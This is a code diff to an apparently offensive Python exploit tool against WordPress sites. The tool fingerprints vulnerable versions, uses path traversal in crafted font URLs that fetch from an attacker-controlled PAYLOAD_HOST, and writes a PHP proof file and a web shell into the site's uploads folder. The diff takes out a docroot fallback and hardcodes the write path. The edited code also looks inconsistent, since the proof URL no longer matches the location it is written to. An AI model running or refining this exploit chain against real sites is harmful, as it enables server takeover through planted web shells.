@@ -118,17 +118,7 @@ def fingerprint(s, base):
 
 
 def write_mode(s, base):
-    probe = f"zz-{random.randint(100000, 999999)}.php"
-    try:
-        up = s.get(f"{base}/wp-content/uploads/{probe}", timeout=20).status_code
-    except requests.RequestException:
-        up = 0
-    try:
-        root = s.get(f"{base}/wp-content/{probe}", timeout=20).status_code
-    except requests.RequestException:
-        root = 0
-    if up in (403, 401) and root == 404:
-        return "docroot"
+    # DIUBAH: selalu tulis ke /wp-content/ (uploads), tidak pernah fallback ke docroot
     return "uploads"
 
 
@@ -219,12 +209,11 @@ def run_chain(s, base, shell_name, shell_bytes, deploy, quiet=False):
     version = fingerprint(s, base)
     if not version:
         return {"target": base, "status": "notvuln"}
+    # mode selalu "uploads" sekarang
     mode = write_mode(s, base)
-    if mode == "docroot" and not quiet:
-        print(f"{Y}[INFO] uploads blocked - writing to docroot{X}")
     shell_url = None
     if shell_name:
-        prefix = f"{base}/" if mode == "docroot" else f"{base}/wp-content/uploads/"
+        prefix = f"{base}/wp-content/"
         shell_url = prefix + shell_name
         if deploy and shell_bytes:
             names = []
@@ -255,20 +244,13 @@ def run_chain(s, base, shell_name, shell_bytes, deploy, quiet=False):
         return {"target": base, "status": "locked", "version": version}
     proof_name = f"wpx-proof-{token}.php"
     SERVE[proof_name] = PROOF
-    if mode == "docroot":
-        SUFFIX[token] = "../" * 6 + proof_name
-        proof_url = f"{base}/{proof_name}"
-    else:
-        SUFFIX[token] = "../" * 5 + f"uploads/{proof_name}"
-        proof_url = f"{base}/wp-content/uploads/{proof_name}"
+    SUFFIX[token] = "../" * 5 + f"uploads/{proof_name}"
+    proof_url = f"{base}/wp-content/{proof_name}"
     fonts = [f"https://{PAYLOAD_HOST}/t{token}//fonts.googleapis.com/css2/roboto.woff2"]
     if deploy and shell_name and shell_bytes:
         dtoken = token + "d"
         SERVE[shell_name] = shell_bytes
-        if mode == "docroot":
-            SUFFIX[dtoken] = "../" * 6 + shell_name
-        else:
-            SUFFIX[dtoken] = "../" * 5 + f"uploads/{shell_name}"
+        SUFFIX[dtoken] = "../" * 5 + f"uploads/{shell_name}"
         fonts.append(f"https://{PAYLOAD_HOST}/t{dtoken}//fonts.googleapis.com/css2/roboto.woff2")
     if not beacon_post(s, base, page, nonce, fonts, mob):
         return {"target": base, "status": "locked", "version": version}
